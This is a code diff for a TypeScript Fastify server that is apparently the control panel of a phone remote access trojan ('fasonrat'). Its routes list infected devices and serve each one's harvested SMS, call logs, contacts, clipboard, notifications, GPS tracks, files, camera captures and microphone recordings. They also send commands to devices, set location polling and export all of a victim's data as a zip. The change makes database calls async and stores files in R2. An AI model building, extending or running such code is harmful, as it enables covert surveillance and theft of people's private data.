@@ -1,5 +1,5 @@
 import type { FastifyInstance } from 'fastify';
-import { getDb, dbHelpers } from '../db/index.js';
+import { getDb, dbHelpers, getFromR2 } from '../db/index.js';
 import { clients, clientFiles, user as userTable } from '../db/schema.js';
 import type { clients as ClientsTable } from '../db/schema.js';
 import { eq, desc, and } from 'drizzle-orm';
@@ -62,12 +62,9 @@ export async function deviceRoutes(app: FastifyInstance) {
   }, async (request) => {
     const user = getRequestUser(request);
     const d = getDb();
-    let allClients;
-    if (user.role === 'admin') {
-      allClients = d.select().from(clients).orderBy(desc(clients.online), desc(clients.lastSeen)).all();
-    } else {
-      allClients = d.select().from(clients).where(eq(clients.ownerId, user.userId)).orderBy(desc(clients.online), desc(clients.lastSeen)).all();
-    }
+    const allClients = user.role === 'admin'
+      ? await d.select().from(clients).orderBy(desc(clients.online), desc(clients.lastSeen))
+      : await d.select().from(clients).where(eq(clients.ownerId, user.userId)).orderBy(desc(clients.online), desc(clients.lastSeen));
     const formatted = allClients.map(formatClient);
     return {
       success: true,
@@ -84,26 +81,24 @@ export async function deviceRoutes(app: FastifyInstance) {
     preHandler: [app.auth, requirePermission('device:view')],
   }, async (request, reply) => {
     const { id } = request.params as { id: string };
-
     const user = getRequestUser(request);
-    if (!canAccessDevice(user, id)) {
+    if (!(await canAccessDevice(user, id))) {
       return reply.code(403).send({ success: false, error: 'You do not have access to this device' });
     }
     const d = getDb();
-    const client = d.select().from(clients).where(eq(clients.id, id)).get();
-    if (!client) {
+    const rows = await d.select().from(clients).where(eq(clients.id, id)).limit(1);
+    if (!rows[0]) {
       return reply.code(404).send({ success: false, error: 'Client not found' });
     }
-    return { success: true, data: formatClient(client) };
+    return { success: true, data: formatClient(rows[0]) };
   });
 
   app.get('/api/client/:id/:page', {
     preHandler: [app.auth],
   }, async (request, reply) => {
     const { id, page } = request.params as { id: string; page: string };
-
     const user = getRequestUser(request);
-    if (!canAccessDevice(user, id)) {
+    if (!(await canAccessDevice(user, id))) {
       return reply.code(403).send({ success: false, error: 'You do not have access to this device' });
     }
     const requiredPermission = PAGE_PERMISSIONS[page];
@@ -114,11 +109,11 @@ export async function deviceRoutes(app: FastifyInstance) {
       return reply.code(403).send({ success: false, error: 'Insufficient permissions' });
     }
     const d = getDb();
-    const client = d.select().from(clients).where(eq(clients.id, id)).get();
-    if (!client) {
+    const rows = await d.select().from(clients).where(eq(clients.id, id)).limit(1);
+    if (!rows[0]) {
       return reply.code(404).send({ success: false, error: 'Client not found' });
     }
-    const data = getPageData(id, page, client);
+    const data = await getPageData(id, page, rows[0]);
     return { success: true, data };
   });
 
@@ -126,20 +121,19 @@ export async function deviceRoutes(app: FastifyInstance) {
     preHandler: [app.auth, requirePermission('device:delete')],
   }, async (request, reply) => {
     const { id } = request.params as { id: string };
-
     const user = getRequestUser(request);
-    if (!canAccessDevice(user, id)) {
+    if (!(await canAccessDevice(user, id))) {
       return reply.code(403).send({ success: false, error: 'You do not have access to this device' });
     }
     const d = getDb();
-    const existing = d.select({ id: clients.id }).from(clients).where(eq(clients.id, id)).get();
-    if (!existing) {
+    const existing = await d.select({ id: clients.id }).from(clients).where(eq(clients.id, id)).limit(1);
+    if (!existing[0]) {
       return reply.code(404).send({ success: false, error: 'Client not found' });
     }
     socketService.disconnectClient(id);
     socketService.setGps(id, 0);
-    d.delete(clients).where(eq(clients.id, id)).run();
-    dbHelpers.addLog('INFO', 'CLIENT', `Client ${id} deleted`);
+    await d.delete(clients).where(eq(clients.id, id));
+    await dbHelpers.addLog('INFO', 'CLIENT', `Client ${id} deleted`);
     return { success: true, message: 'Client deleted' };
   });
 
@@ -147,13 +141,13 @@ export async function deviceRoutes(app: FastifyInstance) {
     preHandler: [app.auth, requirePermission('device:view'), requirePermission('files:download')],
   }, async (request, reply) => {
     const { id } = request.params as { id: string };
-
     const user = getRequestUser(request);
     const d = getDb();
-    if (!canAccessDevice(user, id)) {
+    if (!(await canAccessDevice(user, id))) {
       return reply.code(403).send({ success: false, error: 'You do not have access to this device' });
     }
-    const client = d.select().from(clients).where(eq(clients.id, id)).get();
+    const rows = await d.select().from(clients).where(eq(clients.id, id)).limit(1);
+    const client = rows[0];
     if (!client) {
       return reply.code(404).send({ success: false, error: 'Client not found' });
     }
@@ -173,7 +167,7 @@ export async function deviceRoutes(app: FastifyInstance) {
         'cameras', 'mic_status', 'notification_status',
       ];
       for (const dt of dataTypes) {
-        const raw = dbHelpers.getOrCreateClientData(id, dt);
+        const raw = await dbHelpers.getOrCreateClientData(id, dt);
         let parsed: unknown = safeJsonParse(raw, []);
         if (dt === 'permissions' && Array.isArray(parsed)) {
           parsed = normalizePermissions(parsed);
@@ -191,13 +185,19 @@ export async function deviceRoutes(app: FastifyInstance) {
         upload: 'uploads',
       };
 
-      const allFiles = d.select().from(clientFiles).where(eq(clientFiles.clientId, id)).all();
+      const allFiles = await d.select().from(clientFiles).where(eq(clientFiles.clientId, id));
       for (const file of allFiles) {
         const subfolder = fileTypeMap[file.fileType] || 'other';
         const safeName = (file.originalName || `file_${file.id}`).replace(/[\/\\]/g, '_');
-        const data = file.data as Buffer;
-        if (data && data.length > 0) {
-          zip.addFile(`${folderName}/${subfolder}/${file.id}_${safeName}`, Buffer.from(data));
+        if (file.r2Key) {
+          try {
+            const r2Data = await getFromR2(file.r2Key);
+            if (r2Data && r2Data.length > 0) {
+              zip.addFile(`${folderName}/${subfolder}/${file.id}_${safeName}`, r2Data);
+            }
+          } catch (r2Err: any) {
+            log.warn(`Export skipped R2 object ${file.r2Key}: ${r2Err?.message || String(r2Err)}`);
+          }
         }
       }
       const fileIndex = allFiles.map(f => ({
@@ -206,12 +206,13 @@ export async function deviceRoutes(app: FastifyInstance) {
         originalName: f.originalName,
         mimeType: f.mimeType,
         fileSize: f.fileSize,
+        r2Key: f.r2Key,
         createdAt: f.createdAt,
         path: `${fileTypeMap[f.fileType] || 'other'}/${f.id}_${(f.originalName || '').replace(/[\/\\]/g, '_')}`,
       }));
       zip.addFile(`${folderName}/file-index.json`, Buffer.from(JSON.stringify(fileIndex, null, 2), 'utf-8'));
       const zipBuffer = zip.toBuffer();
-      dbHelpers.addLog('DATA', 'EXPORT', `Exported all data for ${id}`, JSON.stringify({ files: allFiles.length, size: zipBuffer.length }));
+      await dbHelpers.addLog('DATA', 'EXPORT', `Exported all data for ${id}`, JSON.stringify({ files: allFiles.length, size: zipBuffer.length }));
       const safeId = id.replace(/[^a-zA-Z0-9_-]/g, '_');
       reply.header('Content-Type', 'application/zip');
       reply.header('Content-Disposition', `attachment; filename="fasonrat-data-${safeId}.zip"`);
@@ -227,10 +228,9 @@ export async function deviceRoutes(app: FastifyInstance) {
     preHandler: [app.auth, requirePermission('device:command')],
   }, async (request, reply) => {
     const { id, cmd } = request.params as { id: string; cmd: string };
-
     const params = (request.body || {}) as Record<string, unknown>;
     const user = getRequestUser(request);
-    if (!canAccessDevice(user, id)) {
+    if (!(await canAccessDevice(user, id))) {
       return reply.code(403).send({ success: false, error: 'You do not have access to this device' });
     }
     const cmdType = cmd as CmdType;
@@ -244,8 +244,8 @@ export async function deviceRoutes(app: FastifyInstance) {
       }
     }
     const d = getDb();
-    const client = d.select({ id: clients.id }).from(clients).where(eq(clients.id, id)).get();
-    if (!client) {
+    const rows = await d.select({ id: clients.id }).from(clients).where(eq(clients.id, id)).limit(1);
+    if (!rows[0]) {
       return reply.code(404).send({ success: false, error: 'Client not found' });
     }
     const result = socketService.send(id, cmdType, params);
@@ -256,18 +256,17 @@ export async function deviceRoutes(app: FastifyInstance) {
     preHandler: [app.auth, requirePermission('device:gps')],
   }, async (request, reply) => {
     const { id, interval } = request.params as { id: string; interval: string };
-
     const intervalNum = parseInt(interval, 10);
     const user = getRequestUser(request);
-    if (!canAccessDevice(user, id)) {
+    if (!(await canAccessDevice(user, id))) {
       return reply.code(403).send({ success: false, error: 'You do not have access to this device' });
     }
     if (isNaN(intervalNum) || intervalNum < 0 || intervalNum > 3600) {
       return reply.code(400).send({ success: false, error: 'Interval must be between 0 and 3600 seconds' });
     }
     const d = getDb();
-    const client = d.select({ id: clients.id }).from(clients).where(eq(clients.id, id)).get();
-    if (!client) {
+    const rows = await d.select({ id: clients.id }).from(clients).where(eq(clients.id, id)).limit(1);
+    if (!rows[0]) {
       return reply.code(404).send({ success: false, error: 'Client not found' });
     }
     socketService.setGps(id, intervalNum);
@@ -278,28 +277,26 @@ export async function deviceRoutes(app: FastifyInstance) {
     preHandler: [app.auth, requirePermission('users:manage')],
   }, async (request, reply) => {
     const { id } = request.params as { id: string };
-
     const { ownerId } = (request.body || {}) as { ownerId?: string };
-
     const user = getRequestUser(request);
     if (!ownerId) {
       return reply.code(400).send({ success: false, error: 'ownerId is required' });
     }
-    if (user.role !== 'admin' && !canAccessDevice(user, id)) {
+    if (user.role !== 'admin' && !(await canAccessDevice(user, id))) {
       return reply.code(403).send({ success: false, error: 'You can only manage your own devices' });
     }
     const d = getDb();
-    const targetUser = d.select({ id: userTable.id }).from(userTable).where(eq(userTable.id, ownerId)).get();
-    if (!targetUser) {
+    const targetRows = await d.select({ id: userTable.id }).from(userTable).where(eq(userTable.id, ownerId)).limit(1);
+    if (!targetRows[0]) {
       return reply.code(400).send({ success: false, error: 'Target user does not exist' });
     }
-    const client = d.select({ id: clients.id }).from(clients).where(eq(clients.id, id)).get();
-    if (!client) {
+    const clientRows = await d.select({ id: clients.id }).from(clients).where(eq(clients.id, id)).limit(1);
+    if (!clientRows[0]) {
       return reply.code(404).send({ success: false, error: 'Client not found' });
     }
-    dbHelpers.assignDevice(id, ownerId);
+    await dbHelpers.assignDevice(id, ownerId);
     socketService.invalidateDeviceOwner(id);
-    dbHelpers.addLog('ADMIN', 'DEVICE', `Device ${id} assigned to user ${ownerId}`);
+    await dbHelpers.addLog('ADMIN', 'DEVICE', `Device ${id} assigned to user ${ownerId}`);
     return { success: true, message: 'Device assigned' };
   });
 
@@ -307,19 +304,18 @@ export async function deviceRoutes(app: FastifyInstance) {
     preHandler: [app.auth, requirePermission('users:manage')],
   }, async (request, reply) => {
     const { id } = request.params as { id: string };
-
     const user = getRequestUser(request);
-    if (user.role !== 'admin' && !canAccessDevice(user, id)) {
+    if (user.role !== 'admin' && !(await canAccessDevice(user, id))) {
       return reply.code(403).send({ success: false, error: 'You can only manage your own devices' });
     }
     const d = getDb();
-    const client = d.select({ id: clients.id }).from(clients).where(eq(clients.id, id)).get();
-    if (!client) {
+    const clientRows = await d.select({ id: clients.id }).from(clients).where(eq(clients.id, id)).limit(1);
+    if (!clientRows[0]) {
       return reply.code(404).send({ success: false, error: 'Client not found' });
     }
-    dbHelpers.unassignDevice(id);
+    await dbHelpers.unassignDevice(id);
     socketService.invalidateDeviceOwner(id);
-    dbHelpers.addLog('ADMIN', 'DEVICE', `Device ${id} unassigned`);
+    await dbHelpers.addLog('ADMIN', 'DEVICE', `Device ${id} unassigned`);
     return { success: true, message: 'Device unassigned' };
   });
 }
@@ -328,7 +324,7 @@ function safeJsonParse(str: string, fallback: any = []): any {
   try { return JSON.parse(str); } catch { return fallback; }
 }
 
-function getPageData(id: string, page: string, client: any) {
+async function getPageData(id: string, page: string, client: any) {
   switch (page) {
     case 'info': {
       const rawInfo = client.deviceInfo ? safeJsonParse(client.deviceInfo, null) : null;
@@ -336,74 +332,74 @@ function getPageData(id: string, page: string, client: any) {
       return { client: formatClient(client), deviceInfo };
     }
     case 'sms': {
-      const smsData = safeJsonParse(dbHelpers.getOrCreateClientData(id, 'sms'));
+      const smsData = safeJsonParse(await dbHelpers.getOrCreateClientData(id, 'sms'));
       return { list: Array.isArray(smsData) ? smsData : [] };
     }
     case 'calls': {
-      const callsData = safeJsonParse(dbHelpers.getOrCreateClientData(id, 'calls'));
+      const callsData = safeJsonParse(await dbHelpers.getOrCreateClientData(id, 'calls'));
       return { list: Array.isArray(callsData) ? callsData : [] };
     }
     case 'contacts': {
-      const contactsData = safeJsonParse(dbHelpers.getOrCreateClientData(id, 'contacts'));
+      const contactsData = safeJsonParse(await dbHelpers.getOrCreateClientData(id, 'contacts'));
       return { list: Array.isArray(contactsData) ? contactsData : [] };
     }
     case 'wifi': {
-      const wifiData = safeJsonParse(dbHelpers.getOrCreateClientData(id, 'wifi'));
-      const wifiErrorData = safeJsonParse(dbHelpers.getOrCreateClientData(id, 'wifi_error'), null);
+      const wifiData = safeJsonParse(await dbHelpers.getOrCreateClientData(id, 'wifi'));
+      const wifiErrorData = safeJsonParse(await dbHelpers.getOrCreateClientData(id, 'wifi_error'), null);
       return {
         list: Array.isArray(wifiData) ? wifiData : [],
         error: wifiErrorData?.error || (wifiData?.error as string) || null,
       };
     }
     case 'clipboard': {
-      const clipData = safeJsonParse(dbHelpers.getOrCreateClientData(id, 'clipboard'));
+      const clipData = safeJsonParse(await dbHelpers.getOrCreateClientData(id, 'clipboard'));
       return { list: Array.isArray(clipData) ? clipData : [] };
     }
     case 'notifications': {
-      const notifData = safeJsonParse(dbHelpers.getOrCreateClientData(id, 'notifications'));
-      const notifStatus = safeJsonParse(dbHelpers.getOrCreateClientData(id, 'notification_status'), null);
+      const notifData = safeJsonParse(await dbHelpers.getOrCreateClientData(id, 'notifications'));
+      const notifStatus = safeJsonParse(await dbHelpers.getOrCreateClientData(id, 'notification_status'), null);
       return {
         list: Array.isArray(notifData) ? notifData : [],
         status: notifStatus || null,
       };
     }
     case 'permissions': {
-      const rawPerms = safeJsonParse(dbHelpers.getOrCreateClientData(id, 'permissions'));
+      const rawPerms = safeJsonParse(await dbHelpers.getOrCreateClientData(id, 'permissions'));
       return { list: normalizePermissions(rawPerms) };
     }
     case 'apps': {
-      const appsData = safeJsonParse(dbHelpers.getOrCreateClientData(id, 'apps'));
+      const appsData = safeJsonParse(await dbHelpers.getOrCreateClientData(id, 'apps'));
       return { list: Array.isArray(appsData) ? appsData : [] };
     }
     case 'gps': {
-      const gpsData = safeJsonParse(dbHelpers.getOrCreateClientData(id, 'gps'));
+      const gpsData = safeJsonParse(await dbHelpers.getOrCreateClientData(id, 'gps'));
       return {
         list: Array.isArray(gpsData) ? gpsData : [],
         interval: client.gpsInterval,
       };
     }
     case 'files': {
-      const rawFiles = safeJsonParse(dbHelpers.getOrCreateClientData(id, 'files'));
+      const rawFiles = safeJsonParse(await dbHelpers.getOrCreateClientData(id, 'files'));
       const fileList = Array.isArray(rawFiles) ? normalizeFileList(rawFiles) : [];
-      const fileError = safeJsonParse(dbHelpers.getOrCreateClientData(id, 'file_error'), null);
+      const fileError = safeJsonParse(await dbHelpers.getOrCreateClientData(id, 'file_error'), null);
       return { list: fileList, path: client.currentPath, error: fileError?.error || null };
     }
     case 'downloads': {
-      const downloads = dbHelpers.getClientFiles(id, 'download');
-      const uploads = dbHelpers.getClientFiles(id, 'upload');
+      const downloads = await dbHelpers.getClientFiles(id, 'download');
+      const uploads = await dbHelpers.getClientFiles(id, 'upload');
       return { list: [...downloads, ...uploads] };
     }
     case 'camera': {
-      const rawCameras = dbHelpers.getOrCreateClientData(id, 'cameras');
+      const rawCameras = await dbHelpers.getOrCreateClientData(id, 'cameras');
       const cameras = safeJsonParse(rawCameras);
-      const photos = dbHelpers.getClientFiles(id, 'photo');
-      const videos = dbHelpers.getClientFiles(id, 'video');
+      const photos = await dbHelpers.getClientFiles(id, 'photo');
+      const videos = await dbHelpers.getClientFiles(id, 'video');
       const camerasDetected = rawCameras !== '[]';
       return { cameras: cameras || [], photos, videos, permission: camerasDetected ? client.cameraPermission : null };
     }
     case 'mic': {
-      const recordings = dbHelpers.getClientFiles(id, 'recording');
-      const micStatus = safeJsonParse(dbHelpers.getOrCreateClientData(id, 'mic_status'));
+      const recordings = await dbHelpers.getClientFiles(id, 'recording');
+      const micStatus = safeJsonParse(await dbHelpers.getOrCreateClientData(id, 'mic_status'));
       return { list: recordings, status: micStatus || null };
     }
     case 'fason':
@@ -440,8 +436,8 @@ export function formatClient(client: ClientRow) {
   };
 }
 
-function canAccessDevice(user: { userId: string; role: string }, clientId: string): boolean {
+async function canAccessDevice(user: { userId: string; role: string }, clientId: string): Promise<boolean> {
   if (user.role === 'admin') return true;
-  const ownerId = dbHelpers.getDeviceOwnerId(clientId);
+  const ownerId = await dbHelpers.getDeviceOwnerId(clientId);
   return ownerId === user.userId;
 }
